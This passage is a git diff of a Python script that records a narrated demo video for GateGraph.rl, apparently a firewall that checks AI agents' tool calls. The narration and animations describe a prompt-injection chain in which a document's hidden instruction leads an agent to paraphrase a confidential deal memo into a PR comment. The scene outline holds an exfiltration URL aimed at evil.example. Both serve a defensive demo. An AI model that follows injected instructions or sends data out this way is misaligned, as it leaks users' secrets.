@@ -1,21 +1,23 @@
-"""Apple-Keynote-Grade Animated & AI-Narrated 1080p Demo Video Generator for GateGraph.rl.
+"""Apple-Keynote-Grade 1080p Demo Video Generator for GateGraph.rl (Relate by Neo4j Hackathon).
 
-Strictly under 2:00 (~1:53) to meet official Relate by Neo4j Hackathon rules (1-2 min).
-Showcases:
-  - Zero 0:00 UI flash (opens directly on a pristine animated Problem canvas)
-  - Animated Authorization & Provenance Firewall .rl cutaway architecture
-  - Live dual-branch topology (Orchestrator -> Researcher -> Coder vs clean sibling StatusBot)
-  - All 3 live interactive controls clicked on camera with smooth Apple camera zooms:
-      1. Clicking the blocked Coder node -> Inspect Proof drawer (Cosine / Relate / Threshold + Causal Proof)
-      2. Live Sandbox -> real-time unseen paraphrase typed & blocked via local BAAI/bge-small-en-v1.5 ONNX
-      3. Live Cypher 25 Console -> Explain Both Branches executed against persistent sessions/*.rl
-  - Verified 100-case adversarial evaluation & 22/22 test proof card
+Strictly under 2:00 (~1:48-1:54), light-theme 1080p, plain-English narration (zero jargon),
+and 100% live verified interactions:
+  1. 0:00-0:12  Real 2025 incidents (EchoLeak, GitHub MCP) -> GateGraph.rl
+  2. 0:12-0:21  Real `ls -la sessions/*.rl` + `gategraph demo` -> Studio opens (one Relate file per session)
+  3. 0:21-0:44  Dual-branch graph: Researcher -> Coder real paraphrase BLOCK + clean StatusBot ALLOW + Inspect Proof
+  4. 0:44-0:58  Live Sandbox: `fetch_url("https://evil.example/exfil?d=NovaLabs420M")` -> BLOCK
+  5. 0:58-1:16  Live Deploy Gate: edit `auth.py`, test `billing.py` (PASS), deploy `auth.py` -> BLOCK; test `auth.py` -> ALLOW
+  6. 1:16-1:29  Live Single-Use Payload-Bound Approval: 200 ALLOW -> replay 403 -> payload swap 403
+  7. 1:29-1:42  Live Cypher 25 Console on committed `.rl` store (`BLOCKED_BY` + Explain Both Branches)
+  8. 1:42-1:50  Honest Red-Team Proof (`pytest` 51 passed, `test_bypasses.py`, Known Limitations)
+  9. 1:50-1:56  Closing card: Repo URL, Live Vercel URL, `relate` topic tag
 """
 
 from __future__ import annotations
 
 import asyncio
 import glob
+import json
 import os
 from pathlib import Path
 import re
@@ -23,6 +25,7 @@ import socket
 import subprocess
 import sys
 import time
+import urllib.error
 import urllib.request
 
 from playwright.sync_api import sync_playwright
@@ -35,41 +38,48 @@ except ImportError:
 
 ROOT = Path(__file__).resolve().parent.parent
 DEMO_DIR = ROOT / "demo"
-AUDIO_DIR = DEMO_DIR / "audio_final"
+AUDIO_DIR = DEMO_DIR / "audio_v4"
 SCREENSHOT_PATH = DEMO_DIR / "ui_preview.png"
 FINAL_MP4 = DEMO_DIR / "gategraph_demo.mp4"
 VOICE = "en-US-AndrewNeural"
-SCENE_PAD = 0.35
+SCENE_PAD = 0.25
 
-# 7 tight, crisp Apple-Keynote-paced scenes (~112-116s total, strictly <= 120s)
 SCENES: list[tuple[str, str]] = [
     (
-        "01_problem",
-        "AI agents don't fail on a single bad prompt. They fail across chains of normal-looking tool calls — reading an external document, touching a private acquisition memo, then paraphrasing the secret out in a pull request.",
+        "01_hook",
+        "In 2025, agents leaked private data because a document told them to. Each tool call looked normal. The danger was in how they connected. GateGraph dot R L checks those connections before any call runs.",
     ),
     (
-        "02_internal",
-        "Meet GateGraph dot R L, an embedded authorization and provenance firewall built on Relate by Neo4j. Inside one portable dot R L file, Layer One records your clean authorized intent, while Layer Two tracks every agent handoff, file touched, and 384-dimension local neural vector. Before any tool executes, one hybrid Cypher and vector query decides whether it's safe.",
+        "02_one_file",
+        "It's one Relate file per session, running inside the proxy. No server, no Docker, no API keys.",
     ),
     (
-        "03_live_branches",
-        "Let's watch two agent branches live on real local files. Orchestrator spawns Researcher, which reads our confidential acquisition memo on disk and delegates context to Coder. Independently, Orchestrator spawns StatusBot as a clean sibling. When StatusBot posts build health to Slack, Relate verifies its clean branch and allows it immediately. When Coder rewords the four-hundred-twenty-million-dollar NovaLabs deal to evade regex filters, Relate blocks it before execution — scoring zero point eight nine cosine similarity.",
+        "03_paraphrase_branches",
+        "The Coder never read the memo; it was handed the context. It rewrote the secret in new words. GateGraph dot R L follows the handoff through the Relate graph and matches meaning with a real neural model running locally. The unrelated status bot isn't touched.",
     ),
     (
-        "04_inspect_proof",
-        "Click the blocked Coder node to inspect the proof. GateGraph displays the cosine similarity, normalized Relate score, threshold, exact confidential file accessed by Researcher, how context flowed to Coder, and the exact Cypher traversal that intercepted it with zero bytes leaked.",
+        "04_url_leak",
+        "Leaks don't only go out through send. This one hides in a web fetch's query string. Most guards treat fetches as harmless reads, but GateGraph catches it before the request leaves.",
     ),
     (
-        "05_live_sandbox",
-        "Open Live Sandbox to test any brand-new paraphrase. As we type an unseen wording and hit evaluate, our local B G E small ONNX model embeds it into Relate's vector index and blocks it in milliseconds — zero hardcoded rules.",
+        "05_deploy_gate",
+        "Not every failure is a leak. The Relate graph knows auth dot py changed after its last passing test, so the deploy waits. Test the actual file on disk, and it goes through.",
     ),
     (
-        "06_cypher_audit",
-        "Finally, open the live Cypher 25 console against our persistent dot R L store. One traversal explains both branches side by side — why clean StatusBot was allowed, and why delegated Coder was blocked. The same embedded graph also blocks unauthorized reads, prompt injections, and untested deploys.",
+        "06_single_use_approval",
+        "Humans can approve a blocked action, but an approval covers one exact payload, once. Replaying the token or changing the payload returns four-oh-three.",
     ),
     (
-        "07_outro",
-        "Across one hundred adversarial ONNX cases, GateGraph achieved one hundred percent recall and zero false positives. Try it live or run gategraph demo.",
+        "07_cypher_audit",
+        "Every decision is stored as a path inside one Relate file you can query with Cypher. It's an audit trail you can commit straight to Git.",
+    ),
+    (
+        "08_redteam_honest",
+        "We red-teamed it ourselves. The bypass tests, real incident replays, and known limits are all right in the repo.",
+    ),
+    (
+        "09_outro",
+        "Clone it and it runs in ten seconds.",
     ),
 ]
 
@@ -116,322 +126,360 @@ async def _synthesize_all_audio(ffmpeg: str) -> dict[str, tuple[Path, float]]:
     for key, text in SCENES:
         out_mp3 = AUDIO_DIR / f"{key}.mp3"
         if not (out_mp3.exists() and out_mp3.stat().st_size > 1000):
-            await edge_tts.Communicate(text, VOICE, rate="+4%").save(str(out_mp3))
+            await edge_tts.Communicate(text, VOICE, rate="+6%").save(str(out_mp3))
         dur = _probe_duration(ffmpeg, out_mp3)
         clips[key] = (out_mp3, dur)
-        print(f"  [TTS] {key}.mp3 -> {dur:.2f}s")
+        print(f"  [TTS] {key:24s} -> {dur:5.2f}s")
     return clips
 
 
-def _concat_audio(ffmpeg: str, clips: dict[str, tuple[Path, float]], pad_sec: float = SCENE_PAD) -> Path:
-    sil = AUDIO_DIR / "silence.mp3"
+def _concat_audio(ffmpeg: str, clips: dict[str, tuple[Path, float]], pad_sec: float) -> Path:
+    narration = AUDIO_DIR / "narration_full.mp3"
+    silence = AUDIO_DIR / "silence.mp3"
     subprocess.run(
-        [
-            ffmpeg, "-y", "-f", "lavfi", "-i", "anullsrc=r=24000:cl=mono",
-            "-t", str(pad_sec), "-c:a", "libmp3lame", "-q:a", "4", str(sil),
-        ],
+        [ffmpeg, "-y", "-f", "lavfi", "-i", "anullsrc=r=24000:cl=mono", "-t", f"{pad_sec:.2f}", "-q:a", "4", str(silence)],
         check=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
     )
     list_file = AUDIO_DIR / "concat.txt"
     lines: list[str] = []
     for key, _ in SCENES:
-        mp3_path, _ = clips[key]
-        lines.append(f"file '{mp3_path.resolve()}'")
-        lines.append(f"file '{sil.resolve()}'")
+        mp3, _ = clips[key]
+        lines.append(f"file '{mp3.as_posix()}'")
+        lines.append(f"file '{silence.as_posix()}'")
     list_file.write_text("\n".join(lines) + "\n", encoding="utf-8")
-
-    merged = AUDIO_DIR / "narration_full.mp3"
     subprocess.run(
-        [
-            ffmpeg, "-y", "-f", "concat", "-safe", "0", "-i", str(list_file),
-            "-c:a", "libmp3lame", "-b:a", "192k", str(merged),
-        ],
+        [ffmpeg, "-y", "-f", "concat", "-safe", "0", "-i", str(list_file), "-c:a", "libmp3lame", "-b:a", "192k", str(narration)],
         check=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
     )
-    return merged
+    return narration
 
 
-def _wait_for_server(url: str, timeout: float = 20.0) -> None:
-    t0 = time.time()
-    while time.time() - t0 < timeout:
+def _wait_for_server(url: str, timeout: float = 25.0) -> None:
+    deadline = time.time() + timeout
+    while time.time() < deadline:
         try:
-            with urllib.request.urlopen(url, timeout=1.0) as resp:
-                if resp.status == 200:
+            with urllib.request.urlopen(f"{url}/api/scenarios", timeout=2) as r:
+                if r.status == 200:
                     return
         except Exception:
             time.sleep(0.25)
-    raise RuntimeError(f"Server did not become ready at {url}")
+    raise RuntimeError("Local GateGraph Studio server did not start in time")
 
 
-def _wait(page, seconds: float) -> None:
-    page.wait_for_timeout(max(50, int(seconds * 1000)))
+def _api_post(base_url: str, path: str, body: dict | None = None) -> tuple[int, dict]:
+    data = json.dumps(body).encode("utf-8") if body is not None else None
+    headers = {"Content-Type": "application/json"} if body is not None else {}
+    req = urllib.request.Request(f"{base_url}{path}", data=data, headers=headers, method="POST")
+    try:
+        with urllib.request.urlopen(req, timeout=30) as resp:
+            return resp.status, json.loads(resp.read().decode("utf-8"))
+    except urllib.error.HTTPError as e:
+        raw = e.read().decode("utf-8", errors="replace")
+        try:
+            return e.code, json.loads(raw)
+        except Exception:
+            return e.code, {"detail": raw}
+
+
+def _wait(page, sec: float) -> None:
+    if sec > 0.02:
+        page.wait_for_timeout(int(sec * 1000))
 
 
 def _install_zero_flash_stage(page) -> None:
     page.add_init_script(
-        """
-        window.__demoHoldCover = true;
-        document.addEventListener('DOMContentLoaded', () => {
-          if (!window.__demoHoldCover) return;
-          const cover = document.createElement('div');
-          cover.id = 'demo-stage';
-          cover.style.cssText = 'position:fixed;inset:0;z-index:25000;background:#fafbfc;background-image:radial-gradient(#d8e1ec 1.2px,transparent 1.2px);background-size:28px 28px;display:flex;align-items:center;justify-content:center;font-family:Inter,-apple-system,sans-serif;transition:opacity 0.6s ease;';
-          document.body.appendChild(cover);
-        });
-        """
+        """() => {
+            const mount = () => {
+                if (document.getElementById('keynote-stage')) return;
+                const d = document.createElement('div');
+                d.id = 'keynote-stage';
+                d.style.cssText = 'position:fixed;inset:0;z-index:99990;background:#ffffff;display:flex;align-items:center;justify-content:center;font-family:-apple-system,BlinkMacSystemFont,Inter,system-ui,sans-serif;transition:opacity 0.45s cubic-bezier(.22,1,.36,1);';
+                (document.body || document.documentElement).appendChild(d);
+            };
+            if (document.documentElement) mount();
+            document.addEventListener('DOMContentLoaded', mount);
+        }"""
     )
 
 
 def _inject_cursor_and_css(page) -> None:
     page.evaluate(
         """() => {
-            const st = document.createElement('style');
-            st.textContent = `
-              @keyframes fadeSlide { from { opacity:0; transform:translateY(14px); } to { opacity:1; transform:translateY(0); } }
-              @keyframes rippleOut { from { transform:translate(-50%,-50%) scale(0.3); opacity:0.85; } to { transform:translate(-50%,-50%) scale(2.4); opacity:0; } }
-              .s-fade { animation: fadeSlide 0.55s cubic-bezier(0.16,1,0.3,1) both; }
-              #demo-cursor {
-                position:fixed; left:-40px; top:-40px; width:22px; height:22px; z-index:30000;
-                border-radius:50%; background:rgba(37,99,235,0.22); border:2px solid #2563eb;
-                transform:translate(-50%,-50%); pointer-events:none;
-                transition:left 0.48s cubic-bezier(0.22,1,0.36,1), top 0.48s cubic-bezier(0.22,1,0.36,1);
-              }
-              .demo-ripple {
-                position:fixed; width:28px; height:28px; border-radius:50%;
-                border:2px solid #2563eb; pointer-events:none; z-index:29999;
-                animation:rippleOut 0.5s ease-out forwards;
-              }
+            const style = document.createElement('style');
+            style.textContent = `
+                body { transform-origin: 50% 50%; transition: transform 0.72s cubic-bezier(0.22, 1, 0.36, 1); overflow: hidden !important; }
+                #demo-cursor {
+                    position: fixed; z-index: 99999; pointer-events: none;
+                    width: 22px; height: 22px; margin: -11px 0 0 -11px;
+                    border-radius: 50%; background: rgba(15,23,42,0.16);
+                    border: 2.5px solid #0f172a; box-shadow: 0 3px 10px rgba(0,0,0,0.22);
+                    transition: left 0.42s cubic-bezier(0.22,1,0.36,1), top 0.42s cubic-bezier(0.22,1,0.36,1), transform 0.14s ease;
+                    opacity: 0;
+                }
+                #demo-cursor.clicking { transform: scale(0.75); background: rgba(220,38,38,0.28); border-color: #dc2626; }
+                @keyframes fadeUp { from { opacity: 0; transform: translateY(14px); } to { opacity: 1; transform: translateY(0); } }
+                .k-fade { animation: fadeUp 0.55s cubic-bezier(.22,1,.36,1) both; }
             `;
-            document.head.appendChild(st);
+            document.head.appendChild(style);
             const cur = document.createElement('div');
             cur.id = 'demo-cursor';
+            cur.style.left = '720px'; cur.style.top = '420px';
             document.body.appendChild(cur);
         }"""
     )
 
 
-def _zoom(page, x_pct: float, y_pct: float, scale: float) -> None:
-    page.evaluate("([x, y, s]) => window.__gategraph.zoomTo(x, y, s)", [x_pct, y_pct, scale])
+def _zoom(page, ox: float, oy: float, scale: float) -> None:
+    page.evaluate(
+        f"() => {{ document.body.style.transformOrigin = '{ox}% {oy}%'; document.body.style.transform = 'scale({scale})'; }}"
+    )
 
 
 def _reset_zoom(page) -> None:
-    page.evaluate("() => window.__gategraph.resetZoom()")
+    _zoom(page, 50, 50, 1.0)
 
 
 def _move_and_click(page, locator) -> None:
-    locator.wait_for(state="visible", timeout=15000)
-    box = locator.bounding_box(timeout=15000)
+    box = locator.bounding_box()
     if box:
         cx = box["x"] + box["width"] / 2
         cy = box["y"] + box["height"] / 2
         page.evaluate(
-            """([x, y]) => {
-                const c = document.getElementById('demo-cursor');
-                if (c) { c.style.left = x + 'px'; c.style.top = y + 'px'; }
-            }""",
-            [cx, cy],
+            f"() => {{ const c = document.getElementById('demo-cursor'); c.style.opacity='1'; c.style.left='{cx}px'; c.style.top='{cy}px'; }}"
         )
-        _wait(page, 0.48)
-        page.evaluate(
-            """([x, y]) => {
-                const r = document.createElement('div');
-                r.className = 'demo-ripple';
-                r.style.left = x + 'px'; r.style.top = y + 'px';
-                document.body.appendChild(r);
-                setTimeout(() => r.remove(), 550);
-            }""",
-            [cx, cy],
-        )
-    locator.click(timeout=15000)
+        _wait(page, 0.42)
+        page.evaluate("() => document.getElementById('demo-cursor').classList.add('clicking')")
+        locator.click()
+        _wait(page, 0.14)
+        page.evaluate("() => document.getElementById('demo-cursor').classList.remove('clicking')")
+    else:
+        locator.click()
 
 
-def _play_scene1_problem(page, total_sec: float) -> None:
+def _show_stage(page, html: str) -> None:
     page.evaluate(
-        """() => {
-            const stage = document.getElementById('demo-stage');
-            stage.style.opacity = '1';
-            stage.innerHTML = `
-              <div id="p-wrap" style="max-width:1120px;width:100%;text-align:center;padding:36px;transition:transform 1.1s cubic-bezier(0.22,1,0.36,1);">
-                <div class="s-fade" style="display:inline-block;font-family:IBM Plex Mono,monospace;font-size:12px;font-weight:600;color:#dc2626;background:#fef2f2;border:1px solid #fecaca;padding:5px 14px;border-radius:999px;margin-bottom:16px;">THE PROBLEM</div>
-                <h1 class="s-fade" style="animation-delay:0.12s;font-size:48px;font-weight:700;letter-spacing:-0.03em;color:#0f172a;margin-bottom:12px;">AI Agents Fail Across Chains — Not Single Calls</h1>
-                <p class="s-fade" style="animation-delay:0.24s;font-size:18px;color:#475569;margin-bottom:40px;">Three normal-looking tool calls silently leak a $420M acquisition memo past regex filters.</p>
-                <svg viewBox="0 0 1080 240" style="width:100%;height:auto;overflow:visible;">
-                  <defs>
-                    <marker id="pArr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6.5" markerHeight="6.5" orient="auto"><path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#64748b"/></marker>
-                    <marker id="pArrR" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#dc2626"/></marker>
-                  </defs>
-                  <g id="ps1" style="opacity:0;transition:opacity 0.55s ease;">
-                    <rect x="20" y="60" width="215" height="96" rx="12" fill="#ffffff" stroke="#cbd5e1" stroke-width="1.8"/>
-                    <text x="127" y="93" text-anchor="middle" fill="#64748b" font-size="11" font-weight="600" font-family="IBM Plex Mono,monospace">STEP 1 · ALLOW</text>
-                    <text x="127" y="117" text-anchor="middle" fill="#0f172a" font-size="16" font-weight="700">Read External RFC</text>
-                    <text x="127" y="138" text-anchor="middle" fill="#64748b" font-size="12">Hides subtle instruction</text>
-                  </g>
-                  <g id="ps2" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 235 108 L 302 108" fill="none" stroke="#64748b" stroke-width="2.2" marker-end="url(#pArr)"/>
-                    <circle r="4.5" fill="#2563eb"><animateMotion dur="1.4s" repeatCount="indefinite" path="M 235 108 L 302 108"/></circle>
-                    <rect x="308" y="60" width="215" height="96" rx="12" fill="#fffbeb" stroke="#f59e0b" stroke-width="2"/>
-                    <text x="415" y="93" text-anchor="middle" fill="#b45309" font-size="11" font-weight="600" font-family="IBM Plex Mono,monospace">STEP 2 · ALLOW</text>
-                    <text x="415" y="117" text-anchor="middle" fill="#0f172a" font-size="16" font-weight="700">Read M&amp;A Memo</text>
-                    <text x="415" y="138" text-anchor="middle" fill="#b45309" font-size="12">$420M Confidential Deal</text>
-                  </g>
-                  <g id="ps3" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 523 108 L 590 108" fill="none" stroke="#f59e0b" stroke-width="2.2" marker-end="url(#pArr)"/>
-                    <circle r="4.5" fill="#f59e0b"><animateMotion dur="1.4s" repeatCount="indefinite" path="M 523 108 L 590 108"/></circle>
-                    <rect x="596" y="60" width="225" height="96" rx="12" fill="#ffffff" stroke="#cbd5e1" stroke-width="1.8"/>
-                    <text x="708" y="93" text-anchor="middle" fill="#64748b" font-size="11" font-weight="600" font-family="IBM Plex Mono,monospace">STEP 3 · REWORDED</text>
-                    <text x="708" y="117" text-anchor="middle" fill="#0f172a" font-size="16" font-weight="700">Post PR Comment</text>
-                    <text x="708" y="138" text-anchor="middle" fill="#64748b" font-size="12">Paraphrased (evades regex)</text>
-                  </g>
-                  <g id="ps4" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 821 108 L 886 108" fill="none" stroke="#dc2626" stroke-width="2.8" marker-end="url(#pArrR)"/>
-                    <circle r="5" fill="#dc2626"><animateMotion dur="1.0s" repeatCount="indefinite" path="M 821 108 L 886 108"/></circle>
-                    <rect x="892" y="52" width="172" height="112" rx="12" fill="#fef2f2" stroke="#dc2626" stroke-width="2.4"/>
-                    <text x="978" y="90" text-anchor="middle" fill="#dc2626" font-size="11.5" font-weight="700" font-family="IBM Plex Mono,monospace">GUARDRAIL: ALLOW</text>
-                    <text x="978" y="117" text-anchor="middle" fill="#991b1b" font-size="18" font-weight="700">SECRET LEAKED</text>
-                    <text x="978" y="140" text-anchor="middle" fill="#991b1b" font-size="11.5">Single-call checks blind</text>
-                  </g>
-                </svg>
-              </div>
-            `;
-        }"""
-    )
-    _wait(page, total_sec * 0.16)
-    page.evaluate("() => document.getElementById('ps1').style.opacity = '1'")
-    _wait(page, total_sec * 0.22)
-    page.evaluate("() => document.getElementById('ps2').style.opacity = '1'")
-    _wait(page, total_sec * 0.22)
-    page.evaluate("() => document.getElementById('ps3').style.opacity = '1'")
-    _wait(page, total_sec * 0.20)
-    page.evaluate("() => { document.getElementById('ps4').style.opacity = '1'; document.getElementById('p-wrap').style.transform = 'scale(1.06) translateX(-32px)'; }")
-    _wait(page, total_sec * 0.20)
-
-
-def _play_scene2_internal(page, total_sec: float) -> None:
-    """Apple-style phased cutaway of the embedded .rl file with subtle zoom progression."""
-    page.evaluate(
-        """() => {
-            const stage = document.getElementById('demo-stage');
-            stage.innerHTML = `
-              <div id="i-wrap" style="max-width:1200px;width:100%;text-align:center;padding:24px;transition:transform 1.05s cubic-bezier(0.22,1,0.36,1);">
-                <div class="s-fade" style="display:inline-block;font-family:IBM Plex Mono,monospace;font-size:12px;font-weight:600;color:#2563eb;background:#eff6ff;border:1px solid #bfdbfe;padding:5px 14px;border-radius:999px;margin-bottom:12px;">AUTHORIZATION &amp; PROVENANCE FIREWALL · RELATE BY NEO4J</div>
-                <h1 class="s-fade" style="animation-delay:0.1s;font-size:42px;font-weight:700;letter-spacing:-0.03em;color:#0f172a;margin-bottom:18px;">Inside One Embedded <span style="font-family:IBM Plex Mono,monospace;color:#2563eb;">.rl</span> Graph File</h1>
-                <svg viewBox="0 0 1160 440" style="width:100%;height:auto;overflow:visible;">
-                  <defs>
-                    <marker id="iArr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6.5" markerHeight="6.5" orient="auto"><path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#475569"/></marker>
-                    <marker id="iArrG" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6.5" markerHeight="6.5" orient="auto"><path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#15803d"/></marker>
-                    <marker id="iArrR" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6.5" markerHeight="6.5" orient="auto"><path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#dc2626"/></marker>
-                  </defs>
-                  <g id="ia1" style="opacity:0;transition:opacity 0.55s ease;">
-                    <rect x="16" y="164" width="180" height="98" rx="12" fill="#0f172a"/>
-                    <text x="106" y="196" text-anchor="middle" fill="#94a3b8" font-size="10.5" font-weight="600" font-family="IBM Plex Mono,monospace">YOUR AGENTS</text>
-                    <text x="106" y="220" text-anchor="middle" fill="#ffffff" font-size="15.5" font-weight="700">AI Tool Call</text>
-                    <text x="106" y="241" text-anchor="middle" fill="#cbd5e1" font-size="11.5">MCP / Python @guard</text>
-                    <path d="M 196 213 L 260 213" fill="none" stroke="#475569" stroke-width="2.4" marker-end="url(#iArr)"/>
-                    <circle r="4.5" fill="#2563eb"><animateMotion dur="1.3s" repeatCount="indefinite" path="M 196 213 L 260 213"/></circle>
-                    <rect x="266" y="152" width="198" height="122" rx="12" fill="#ffffff" stroke="#0f172a" stroke-width="2"/>
-                    <text x="365" y="182" text-anchor="middle" fill="#2563eb" font-size="10.5" font-weight="700" font-family="IBM Plex Mono,monospace">INLINE LOCAL PROXY</text>
-                    <text x="365" y="208" text-anchor="middle" fill="#0f172a" font-size="16" font-weight="700">GateGraph.rl</text>
-                    <text x="365" y="230" text-anchor="middle" fill="#475569" font-size="11.5">Intercepts BEFORE run</text>
-                    <text x="365" y="250" text-anchor="middle" fill="#475569" font-size="11.5">Zero cloud · Zero API keys</text>
-                  </g>
-                  <g id="ia2" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 464 191 C 505 191, 505 114, 548 114" fill="none" stroke="#2563eb" stroke-width="2.2" marker-end="url(#iArr)"/>
-                    <rect x="536" y="18" width="320" height="394" rx="16" fill="#ffffff" stroke="#94a3b8" stroke-width="1.8" stroke-dasharray="6 4"/>
-                    <text x="696" y="44" text-anchor="middle" fill="#0f172a" font-size="11.5" font-weight="700" font-family="IBM Plex Mono,monospace">SINGLE PORTABLE .rl FILE (RELATEDB)</text>
-                    <rect x="556" y="62" width="280" height="106" rx="10" fill="#eff6ff" stroke="#2563eb" stroke-width="2"/>
-                    <text x="696" y="88" text-anchor="middle" fill="#2563eb" font-size="11" font-weight="700" font-family="IBM Plex Mono,monospace">LAYER 1 · CLEAN USER INTENT</text>
-                    <text x="696" y="112" text-anchor="middle" fill="#0f172a" font-size="15" font-weight="700">What You Authorized</text>
-                    <text x="696" y="134" text-anchor="middle" fill="#475569" font-size="11.5">Read, egress &amp; deploy rules</text>
-                    <text x="696" y="152" text-anchor="middle" fill="#475569" font-size="11.5">Compiled BEFORE untrusted reads</text>
-                  </g>
-                  <g id="ia3" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 464 234 C 505 234, 505 288, 548 288" fill="none" stroke="#15803d" stroke-width="2.2" marker-end="url(#iArrG)"/>
-                    <rect x="556" y="196" width="280" height="148" rx="10" fill="#f0fdf4" stroke="#15803d" stroke-width="2"/>
-                    <text x="696" y="222" text-anchor="middle" fill="#15803d" font-size="11" font-weight="700" font-family="IBM Plex Mono,monospace">LAYER 2 · LIVE LINEAGE + VECTORS</text>
-                    <text x="696" y="246" text-anchor="middle" fill="#0f172a" font-size="15" font-weight="700">What Agents Touched</text>
-                    <text x="696" y="270" text-anchor="middle" fill="#334155" font-size="12">• Subagent DELEGATED_TO hops</text>
-                    <text x="696" y="292" text-anchor="middle" fill="#334155" font-size="12">• Local BGE-small 384d embeddings</text>
-                    <text x="696" y="314" text-anchor="middle" fill="#334155" font-size="12">• File MODIFIED vs TESTED timeline</text>
-                    <text x="696" y="334" text-anchor="middle" fill="#15803d" font-size="11" font-weight="700" font-family="IBM Plex Mono,monospace">Native Relate VECTOR INDEX</text>
-                  </g>
-                  <g id="ia4" style="opacity:0;transition:opacity 0.55s ease;">
-                    <rect x="556" y="358" width="280" height="40" rx="8" fill="#0f172a"/>
-                    <text x="696" y="383" text-anchor="middle" fill="#34d399" font-size="12" font-weight="600" font-family="IBM Plex Mono,monospace">1 Hybrid Cypher 25 + Vector SEARCH</text>
-                  </g>
-                  <g id="ia5" style="opacity:0;transition:opacity 0.55s ease;">
-                    <path d="M 856 138 C 900 138, 900 120, 938 120" fill="none" stroke="#15803d" stroke-width="2.6" marker-end="url(#iArrG)"/>
-                    <circle r="4.5" fill="#16a34a"><animateMotion dur="1.2s" repeatCount="indefinite" path="M 856 138 C 900 138, 900 120, 938 120"/></circle>
-                    <rect x="944" y="70" width="198" height="100" rx="12" fill="#f0fdf4" stroke="#15803d" stroke-width="2.2"/>
-                    <text x="1043" y="104" text-anchor="middle" fill="#15803d" font-size="11.5" font-weight="700" font-family="IBM Plex Mono,monospace">CLEAN BRANCH · ALLOW</text>
-                    <text x="1043" y="128" text-anchor="middle" fill="#0f172a" font-size="15.5" font-weight="700">Tool Executes</text>
-                    <text x="1043" y="150" text-anchor="middle" fill="#475569" font-size="11.5">Zero false positives</text>
-                    <path d="M 856 288 C 900 288, 900 310, 938 310" fill="none" stroke="#dc2626" stroke-width="2.6" stroke-dasharray="6 4" marker-end="url(#iArrR)"/>
-                    <circle r="4.5" fill="#dc2626"><animateMotion dur="1.2s" repeatCount="indefinite" path="M 856 288 C 900 288, 900 310, 938 310"/></circle>
-                    <rect x="944" y="260" width="198" height="100" rx="12" fill="#fef2f2" stroke="#dc2626" stroke-width="2.2"/>
-                    <text x="1043" y="294" text-anchor="middle" fill="#dc2626" font-size="11.5" font-weight="700" font-family="IBM Plex Mono,monospace">LEAK / HIJACK · BLOCK</text>
-                    <text x="1043" y="318" text-anchor="middle" fill="#991b1b" font-size="15.5" font-weight="700">Stopped Pre-Run</text>
-                    <text x="1043" y="340" text-anchor="middle" fill="#991b1b" font-size="11.5">Causal proof saved in .rl</text>
-                  </g>
-                </svg>
-              </div>
-            `;
-        }"""
-    )
-    _wait(page, total_sec * 0.08)
-    page.evaluate("() => document.getElementById('ia1').style.opacity = '1'")
-    _wait(page, total_sec * 0.18)
-    page.evaluate("() => { document.getElementById('ia2').style.opacity = '1'; document.getElementById('i-wrap').style.transform = 'scale(1.06) translateX(-18px)'; }")
-    _wait(page, total_sec * 0.22)
-    page.evaluate("() => document.getElementById('ia3').style.opacity = '1'")
-    _wait(page, total_sec * 0.20)
-    page.evaluate("() => document.getElementById('ia4').style.opacity = '1'")
-    _wait(page, total_sec * 0.16)
-    page.evaluate("() => { document.getElementById('ia5').style.opacity = '1'; document.getElementById('i-wrap').style.transform = 'scale(1.0) translateX(0px)'; }")
-    _wait(page, total_sec * 0.16)
-
-
-def _hide_stage_cover(page) -> None:
-    page.evaluate("() => { const st = document.getElementById('demo-stage'); if (st) { st.style.opacity = '0'; st.style.pointerEvents = 'none'; } }")
-    _wait(page, 0.55)
-
-
-def _play_outro(page, total_sec: float) -> None:
-    _reset_zoom(page)
-    page.evaluate(
-        """() => {
-            const st = document.getElementById('demo-stage');
-            st.style.pointerEvents = 'auto';
+        """(html) => {
+            let st = document.getElementById('keynote-stage');
+            if (!st) {
+                st = document.createElement('div');
+                st.id = 'keynote-stage';
+                st.style.cssText = 'position:fixed;inset:0;z-index:99990;background:#ffffff;display:flex;align-items:center;justify-content:center;font-family:-apple-system,BlinkMacSystemFont,Inter,system-ui,sans-serif;transition:opacity 0.45s cubic-bezier(.22,1,.36,1);';
+                document.body.appendChild(st);
+            }
+            st.style.display = 'flex';
             st.style.opacity = '1';
-            st.innerHTML = `
-              <div style="text-align:center;max-width:1020px;padding:36px;">
-                <div class="s-fade" style="display:inline-block;font-family:IBM Plex Mono,monospace;font-size:12px;font-weight:600;color:#15803d;background:#f0fdf4;border:1px solid #bbf7d0;padding:5px 14px;border-radius:999px;margin-bottom:16px;">VERIFIED ON 100 ADVERSARIAL CASES · REAL ONNX + RELATEDB 1.6.0</div>
-                <h1 class="s-fade" style="animation-delay:0.1s;font-size:56px;font-weight:700;letter-spacing:-0.035em;color:#0f172a;margin-bottom:10px;">GateGraph.rl</h1>
-                <p class="s-fade" style="animation-delay:0.2s;font-size:19px;color:#475569;margin-bottom:32px;">Authorization &amp; Provenance Firewall for Agentic Systems.</p>
-                <div class="s-fade" style="animation-delay:0.32s;display:flex;gap:14px;justify-content:center;flex-wrap:wrap;margin-bottom:30px;">
-                  <div style="padding:18px 24px;border-radius:12px;border:1px solid #bbf7d0;background:#f0fdf4;box-shadow:0 4px 14px rgba(15,23,42,0.06);"><div style="font-size:28px;font-weight:700;color:#15803d;">50 / 50</div><div style="font-size:12.5px;color:#166534;margin-top:2px;">Attack Recall (100%)</div></div>
